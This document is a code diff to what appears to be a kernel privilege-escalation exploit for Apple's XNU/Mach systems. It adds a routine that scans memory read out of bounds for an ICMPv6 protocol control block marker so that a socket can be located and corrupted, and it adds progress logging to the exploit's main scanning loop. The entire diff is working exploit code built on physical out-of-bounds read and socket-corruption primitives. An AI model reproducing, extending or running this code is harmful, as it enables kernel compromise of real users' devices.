@@ -507,6 +507,36 @@ int find_and_corrupt_socket(mach_port_t memoryObject, mach_vm_offset_t seekingOf
 		break;
 	}
 
+	// Secondary identification, ported from rooootdev/lara: a freshly attached
+	// ICMPv6 PCB carries inp6_cksum = -1 at pcb+0x150, so the 8-byte pattern
+	// 0x0000ffffffffffff sits exactly (OFFSET_ICMP6FILT + 8) past the PCB base.
+	// This is the same anchor lara uses; it catches a PCB whose gencnt was
+	// already recycled out of [firstPcbId, lastPcbId].
+	if (!targetFound) {
+		const uint64_t marker = 0x0000ffffffffffffULL;
+		for (uint64_t off = OFFSET_ICMP6FILT + 8; off + 8 <= OOB_SIZE; off += 8) {
+			if (*(uint64_t *)((uintptr_t)readBuffer + off) != marker) {
+				continue;
+			}
+			uint64_t cand = off - (OFFSET_ICMP6FILT + 8);
+			if (cand + 0x200 > OOB_SIZE) {
+				continue;
+			}
+			uint64_t gencnt = *(uint64_t *)((uintptr_t)readBuffer + cand + 0x78);
+			if (gencnt < firstPcbId || gencnt > lastPcbId) {
+				continue;
+			}
+			uint64_t sockPtr = *(uint64_t *)((uintptr_t)readBuffer + cand + OFFSET_PCB_SOCKET);
+			if ((sockPtr & 0xFFFF000000000000ULL) != 0xFFFF000000000000ULL) {
+				continue;
+			}
+			pcbStartOffset = cand;
+			targetFound = true;
+			printf("[+] pcb found by icmp6 marker at %#llx\n", off);
+			break;
+		}
+	}
+
 	if (!targetFound) {
 		void *found = NULL;
 		do {
@@ -676,7 +706,12 @@ void pe_v1(void)
 		// Never let seekingOffset + pcSize cross the end of the memory object:
 		// mach_vm_map() inside free_thread maps `pcSize` bytes at this object
 		// offset and returns KERN_INVALID_ARGUMENT past the last page.
+		uint64_t scanIters = 0;
 		while (seekingOffset + pcSize <= searchMappingSize) {
+			if ((scanIters++ & 0xFFF) == 0) {
+				printf("[i] map %llu offset %#llx\n", s, (uint64_t)seekingOffset);
+				fflush(stdout);
+			}
 			kr = physical_oob_read_mo(memoryObject, seekingOffset, OOB_SIZE, OOB_OFFSET, readBuffer);
 				if (kr == KERN_SUCCESS) {
 					if (find_and_corrupt_socket(memoryObject, seekingOffset, readBuffer, writeBuffer, targetInpGencntList, false) == KERN_SUCCESS) {
@@ -686,6 +721,8 @@ void pe_v1(void)
 				}
 				seekingOffset += PAGE_SIZE;
 			}
+			printf("[i] map %llu exhausted (no usable PCB)\n", s);
+			fflush(stdout);
 			kr = mach_port_deallocate(mach_task_self(), memoryObject);
 			if (kr != KERN_SUCCESS) {
 				printf("[-] mach_port_deallocate failed!!!\n");
